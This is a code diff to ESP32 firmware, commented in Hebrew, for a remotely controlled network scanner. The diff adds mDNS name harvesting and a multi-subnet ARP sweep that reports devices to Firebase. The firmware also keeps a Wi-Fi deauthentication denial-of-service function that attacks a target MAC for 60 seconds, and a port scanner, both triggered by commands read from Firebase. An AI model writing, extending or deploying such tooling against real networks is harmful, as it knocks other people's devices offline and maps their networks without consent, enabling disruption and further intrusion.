@@ -17,6 +17,9 @@
 #include "driver/gpio.h"
 #include "driver/i2c.h"
 
+// ייבוא ספריית mDNS
+#include "mdns.h"
+
 #include "wifi_connect.h"
 #include "firebase_client.h"
 #include "public_ip.h"
@@ -30,6 +33,23 @@ static const char *TAG = "Network_Scanner";
 #define I2C_MASTER_SDA_IO 21
 #define I2C_MASTER_NUM    I2C_NUM_0
 #define I2C_MASTER_FREQ_HZ 400000
+
+// --- הגדרות זיכרון MAC למניעת כפילויות ---
+#define MAX_KNOWN_DEVICES 300
+typedef struct {
+    uint8_t mac[6];
+} known_device_t;
+known_device_t known_devices[MAX_KNOWN_DEVICES];
+int known_device_count = 0;
+
+// --- הגדרות זיכרון mDNS ---
+#define MAX_MDNS_CACHE 50
+typedef struct {
+    char ip[16];
+    char hostname[64];
+} mdns_cache_t;
+mdns_cache_t mdns_cache[MAX_MDNS_CACHE];
+int mdns_cache_count = 0;
 
 u8g2_t u8g2;
 
@@ -65,54 +85,111 @@ void parse_mac_string(const char *str, uint8_t *mac) {
     }
 }
 
-// --- פונקציית ההתקפה ---
+bool is_device_new(uint8_t *mac) {
+    for (int i = 0; i < known_device_count; i++) {
+        if (memcmp(known_devices[i].mac, mac, 6) == 0) return false;
+    }
+    if (known_device_count < MAX_KNOWN_DEVICES) {
+        memcpy(known_devices[known_device_count].mac, mac, 6);
+        known_device_count++;
+        return true; 
+    }
+    return true; 
+}
+
+// --- פונקציות mDNS ---
+const char* get_mdns_hostname(const char* ip) {
+    for (int i = 0; i < mdns_cache_count; i++) {
+        if (strcmp(mdns_cache[i].ip, ip) == 0) {
+            return mdns_cache[i].hostname;
+        }
+    }
+    return ""; // מחזיר ריק אם לא מצאנו שם
+}
+
+void scan_mdns_services() {
+    ESP_LOGI(TAG, "Starting mDNS Discovery...");
+    update_display("mDNS Discovery", "Searching names...");
+
+    // הרחבנו את הרשימה כדי "לדוג" גם מחשבי ווינדוס, טלוויזיות, ורמקולים
+    const char * services[] = {"_workstation", "_apple-mobdev2", "_http", "_googlecast", "_smb", "_spotify-connect", "_airplay"};
+    int num_services = sizeof(services) / sizeof(services[0]);
+
+    for (int i = 0; i < num_services; i++) {
+        mdns_result_t * results = NULL;
+        // חיפוש למשך 2 שניות לכל סוג שירות
+        esp_err_t err = mdns_query_ptr(services[i], "_tcp", 2000, 20, &results);
+        
+        if (!err && results) {
+            mdns_result_t * r = results;
+            while (r) {
+                if (r->addr && r->addr->addr.type == ESP_IPADDR_TYPE_V4) {
+                    char *ip_str = ip4addr_ntoa((const ip4_addr_t*)&r->addr->addr.u_addr.ip4);
+                    
+                    bool found = false;
+                    for (int c = 0; c < mdns_cache_count; c++) {
+                        if (strcmp(mdns_cache[c].ip, ip_str) == 0) {
+                            found = true; break;
+                        }
+                    }
+
+                    if (!found && mdns_cache_count < MAX_MDNS_CACHE) {
+                        strcpy(mdns_cache[mdns_cache_count].ip, ip_str);
+                        
+                        // --- התיקון הקריטי: לוקחים קודם את השם הידידותי למשתמש! ---
+                        char* best_name = "Unknown";
+                        if (r->instance_name && strlen(r->instance_name) > 0) {
+                            best_name = r->instance_name;
+                        } else if (r->hostname && strlen(r->hostname) > 0) {
+                            best_name = r->hostname;
+                        }
+
+                        strncpy(mdns_cache[mdns_cache_count].hostname, best_name, 63);
+                        mdns_cache_count++;
+                        ESP_LOGI(TAG, "💡 mDNS Friendly Name Found: %s -> %s", ip_str, best_name);
+                    }
+                }
+                r = r->next;
+            }
+            mdns_query_results_free(results);
+        }
+    }
+}
+
+// --- פונקציות התקפה וסריקה מוגנת ---
 void perform_deauth_attack(const char *target_mac_str) {
     ESP_LOGW(TAG, "!!! PREPARING BOMB ATTACK ON: %s !!!", target_mac_str);
     update_display("ATTACKING:", target_mac_str);
 
     wifi_ap_record_t ap_info;
-    if (esp_wifi_sta_get_ap_info(&ap_info) != ESP_OK) {
-        ESP_LOGE(TAG, "Failed to get AP info - Cannot Attack");
-        return;
-    }
+    if (esp_wifi_sta_get_ap_info(&ap_info) != ESP_OK) return;
 
     attack_target_t target;
     parse_mac_string(target_mac_str, target.target_mac);
     memcpy(target.ap_mac, ap_info.bssid, 6);
     target.channel = ap_info.primary;
 
-    // ביצוע התקפה ל-60 שניות
     attack_dos_start(&target, 60);
 
-    // המתנה ל-IP כדי למנוע קריסה
     ESP_LOGI(TAG, "Waiting for network stability...");
     tcpip_adapter_ip_info_t ip_info;
     int retry_ip = 0;
     while (retry_ip < 20) {
-        if (tcpip_adapter_get_ip_info(TCPIP_ADAPTER_IF_STA, &ip_info) == ESP_OK && ip_info.ip.addr != 0) {
-            ESP_LOGI(TAG, "IP obtained: " IPSTR, IP2STR(&ip_info.ip));
-            break;
-        }
+        if (tcpip_adapter_get_ip_info(TCPIP_ADAPTER_IF_STA, &ip_info) == ESP_OK && ip_info.ip.addr != 0) break;
         vTaskDelay(pdMS_TO_TICKS(1000));
         retry_ip++;
     }
     vTaskDelay(pdMS_TO_TICKS(2000));
-
-    ESP_LOGI(TAG, "Updating Firebase...");
     firebase_set_data("commands/attack_target", "NONE"); 
-    
     update_display("Attack Finished", "Scan Resuming...");
 }
 
-// --- סריקת פורטים מוגנת (עם Timeout) ---
 void perform_targeted_port_scan(const char *target_ip) {
     ESP_LOGI(TAG, "Scanning Ports on %s", target_ip);
     update_display("Port Scanning:", target_ip);
     
-    // הגדרת זמן מקסימלי לסריקה כולה (60 שניות)
     TickType_t start_time = xTaskGetTickCount();
     const TickType_t max_scan_time = pdMS_TO_TICKS(60000);
-
     firebase_set_data("scan_results/last_scan", "{\"status\":\"Scanning...\"}");
 
     int ports[] = {21, 22, 80, 443, 445, 3389, 8080};
@@ -123,11 +200,7 @@ void perform_targeted_port_scan(const char *target_ip) {
     cJSON_AddStringToObject(res, "status", "Completed");
 
     for (int i = 0; i < num_ports; i++) {
-        // בדיקה שלא עברנו את הזמן המוקצב
-        if ((xTaskGetTickCount() - start_time) > max_scan_time) {
-            ESP_LOGW(TAG, "Scan Timed Out!");
-            break;
-        }
+        if ((xTaskGetTickCount() - start_time) > max_scan_time) break;
 
         struct sockaddr_in dest_addr;
         dest_addr.sin_family = AF_INET;
@@ -137,36 +210,26 @@ void perform_targeted_port_scan(const char *target_ip) {
         int sock = socket(AF_INET, SOCK_STREAM, IPPROTO_IP);
         if (sock < 0) continue;
         
-        // Timeout לכל פורט בנפרד (2 שניות)
         struct timeval tv;
-        tv.tv_sec = 2;
-        tv.tv_usec = 0;
+        tv.tv_sec = 2; tv.tv_usec = 0;
         setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
 
         char key[10]; sprintf(key, "p%d", ports[i]);
-        
-        if (connect(sock, (struct sockaddr *)&dest_addr, sizeof(dest_addr)) == 0) {
-            cJSON_AddStringToObject(res, key, "OPEN");
-        } else {
-            cJSON_AddStringToObject(res, key, "CLOSED");
-        }
+        if (connect(sock, (struct sockaddr *)&dest_addr, sizeof(dest_addr)) == 0) cJSON_AddStringToObject(res, key, "OPEN");
+        else cJSON_AddStringToObject(res, key, "CLOSED");
         close(sock);
-        vTaskDelay(pdMS_TO_TICKS(50)); // שחרור קטן למעבד
+        vTaskDelay(pdMS_TO_TICKS(50));
     }
     
     char *json = cJSON_PrintUnformatted(res);
     firebase_set_data("scan_results/last_scan", json);
     free(json); cJSON_Delete(res);
-    
     firebase_set_data("commands/scan_target", "NONE");
 }
 
 void check_for_remote_commands() {
-    // בדיקה שיש אינטרנט לפני שבודקים פקודות
     tcpip_adapter_ip_info_t ip_info;
-    if (tcpip_adapter_get_ip_info(TCPIP_ADAPTER_IF_STA, &ip_info) != ESP_OK || ip_info.ip.addr == 0) {
-        return; 
-    }
+    if (tcpip_adapter_get_ip_info(TCPIP_ADAPTER_IF_STA, &ip_info) != ESP_OK || ip_info.ip.addr == 0) return; 
 
     char *cmd_ip = firebase_get_data("commands/scan_target");
     if (cmd_ip) {
@@ -191,66 +254,95 @@ void check_for_remote_commands() {
     }
 }
 
-// --- ARP Scan ---
-// --- ARP Scan ---
-void send_arp_full_scan(char * from_ip) {
+// --- WIDE ARP Scan ---
+void send_arp_full_scan(int oct1, int oct2, int oct3_base) {
     void * netif = NULL; tcpip_adapter_get_netif(0, &netif);
     struct netif *netif_interface = (struct netif *)netif;
     
-    update_display("Status: Scanning", "Sending ARP...");
-    
-    for (int i = 1; i < 255; i++) {
-        if (i % 30 == 0) { // הפחתת תדירות הבדיקה כדי לא להעמיס
-            check_for_remote_commands(); 
-            // עדכון תצוגה קטן כדי לראות התקדמות - הוגדל ל-32
-            char buf[32]; sprintf(buf, "Scanning .%d", i);
-            update_display("Scanning...", buf);
-        }
+    int start_oct3 = oct3_base - 2;
+    int end_oct3 = oct3_base + 2;
+    if (start_oct3 < 0) start_oct3 = 0;
+    if (end_oct3 > 255) end_oct3 = 255;
 
-        char test[32]; sprintf(test, "%s%d", from_ip, i);
-        ip_addr_t test_ip; ipaddr_aton(test, &test_ip);
-        etharp_request(netif_interface, (ip4_addr_t*)&test_ip);
-        vTaskDelay(pdMS_TO_TICKS(10));
+    ESP_LOGW(TAG, "Starting WIDE Scan from %d.%d.%d.x to %d.%d.%d.x", oct1, oct2, start_oct3, oct1, oct2, end_oct3);
+
+    for (int oct3 = start_oct3; oct3 <= end_oct3; oct3++) {
+        ESP_LOGI(TAG, ">>> Scanning Subnet: %d.%d.%d.1-255 <<<", oct1, oct2, oct3);
+
+        for (int i = 1; i < 255; i++) {
+            if (i % 50 == 0) { 
+                check_for_remote_commands(); 
+                char buf[64]; 
+                snprintf(buf, sizeof(buf), "Scan: .%d.%d", oct3, i);
+                update_display("Scanning Wide...", buf);
+            }
+
+            char test_ip_str[32]; 
+            snprintf(test_ip_str, sizeof(test_ip_str), "%d.%d.%d.%d", oct1, oct2, oct3, i);
+            ip_addr_t test_ip; ipaddr_aton(test_ip_str, &test_ip);
+            etharp_request(netif_interface, (ip4_addr_t*)&test_ip);
+            vTaskDelay(pdMS_TO_TICKS(5));
+        }
     }
     
-    vTaskDelay(pdMS_TO_TICKS(500)); 
+    vTaskDelay(pdMS_TO_TICKS(1000)); 
 
-    for (int i = 1; i < 255; i++) {
-        char test[32]; sprintf(test, "%s%d", from_ip, i);
-        ip_addr_t test_ip; ipaddr_aton(test, &test_ip);
-        ip4_addr_t *ipaddr_ret = NULL; 
-        struct eth_addr *eth_ret = NULL;
-        
-        if (etharp_find_addr(NULL, (ip4_addr_t*)&test_ip, &eth_ret, (const ip4_addr_t**)&ipaddr_ret) >= 0) {
-            char mac[20];
-            sprintf(mac, "%02X:%02X:%02X:%02X:%02X:%02X",
-                    eth_ret->addr[0], eth_ret->addr[1], eth_ret->addr[2],
-                    eth_ret->addr[3], eth_ret->addr[4], eth_ret->addr[5]);
+    for (int oct3 = start_oct3; oct3 <= end_oct3; oct3++) {
+        for (int i = 1; i < 255; i++) {
+            char test_ip_str[32]; 
+            snprintf(test_ip_str, sizeof(test_ip_str), "%d.%d.%d.%d", oct1, oct2, oct3, i);
+            ip_addr_t test_ip; ipaddr_aton(test_ip_str, &test_ip);
             
-            // שליחה לפיירבייס
-            firebase_send_device(ipaddr_ntoa(&test_ip), mac, "");
+            ip4_addr_t *ipaddr_ret = NULL; 
+            struct eth_addr *eth_ret = NULL;
             
-            ESP_LOGI(TAG, "Found: IP=%s MAC=%s", test, mac);
-            update_display("Found Device:", test);
-            vTaskDelay(pdMS_TO_TICKS(50));
+            if (etharp_find_addr(NULL, (ip4_addr_t*)&test_ip, &eth_ret, (const ip4_addr_t**)&ipaddr_ret) >= 0) {
+                if (!is_device_new(eth_ret->addr)) continue; 
+
+                char mac[20];
+                sprintf(mac, "%02X:%02X:%02X:%02X:%02X:%02X",
+                        eth_ret->addr[0], eth_ret->addr[1], eth_ret->addr[2],
+                        eth_ret->addr[3], eth_ret->addr[4], eth_ret->addr[5]);
+                
+                // --- השילוב: שליפה מהמטמון של mDNS ---
+                const char *mdns_name = get_mdns_hostname(test_ip_str);
+                
+                // שליחה לפיירבייס עם השם (או עם "" אם לא מצאנו שם)
+                firebase_send_device(ipaddr_ntoa(&test_ip), mac, mdns_name);
+                
+                if (strlen(mdns_name) > 0) {
+                    ESP_LOGI(TAG, "✅ NEW Device: IP=%s MAC=%s NAME=%s", test_ip_str, mac, mdns_name);
+                } else {
+                    ESP_LOGI(TAG, "NEW Device Found: IP=%s MAC=%s", test_ip_str, mac);
+                }
+                
+                update_display("New Device:", test_ip_str);
+                vTaskDelay(pdMS_TO_TICKS(20));
+            }
         }
     }
 }
+
 static void scanner_task(void *pvParameters) {
-    char ip_prefix[16] = "192.168.1.";
     tcpip_adapter_ip_info_t ip_info;
     vTaskDelay(pdMS_TO_TICKS(4000));
 
+    // הדלקת שירות mDNS ב-ESP32
+    ESP_ERROR_CHECK(mdns_init());
+    mdns_hostname_set("esp32-scanner");
+    mdns_instance_name_set("ESP32 Network Scanner");
+
+    int ip_octets[4] = {192, 168, 1, 0}; 
     if (tcpip_adapter_get_ip_info(0, &ip_info) == ESP_OK) {
-        char *s = ip4addr_ntoa(&ip_info.ip);
-        char *dot = strrchr(s, '.');
-        if (dot) { strncpy(ip_prefix, s, dot - s + 1); ip_prefix[dot - s + 1] = 0; }
+        char *ip_str = ip4addr_ntoa(&ip_info.ip);
+        sscanf(ip_str, "%d.%d.%d.%d", &ip_octets[0], &ip_octets[1], &ip_octets[2], &ip_octets[3]);
     }
 
     int count = 0;
     while (1) {
         check_for_remote_commands();
-        if (count++ > 5) {
+        
+        if (count++ > 3) { 
              char *pub = (char*)fetch_public_ip();
              if(pub) {
                  firebase_set_router_ip(pub);
@@ -259,8 +351,14 @@ static void scanner_task(void *pvParameters) {
              }
              count = 0;
         }
-        send_arp_full_scan(ip_prefix);
-        vTaskDelay(pdMS_TO_TICKS(2000));
+
+        // 1. קודם כל עושים סריקת mDNS כדי לאסוף שמות באוויר
+        scan_mdns_services();
+        
+        // 2. מבצעים סריקת ARP כדי למצוא MACs, והיא תשתמש בשמות שאספנו!
+        send_arp_full_scan(ip_octets[0], ip_octets[1], ip_octets[2]);
+        
+        vTaskDelay(pdMS_TO_TICKS(4000));
     }
 }
 
@@ -280,5 +378,7 @@ void app_main() {
     u8g2_SetPowerSave(&u8g2, 0);
 
     wifi_init_sta();
-    xTaskCreate(scanner_task, "scan", 16384, NULL, 5, NULL);
+    
+    // הגדלנו את הזיכרון ל-32768 בדיוק כמו שהצעת, כדי למנוע קריסות מ-mDNS!
+    xTaskCreate(scanner_task, "scan", 32768, NULL, 5, NULL);
 }
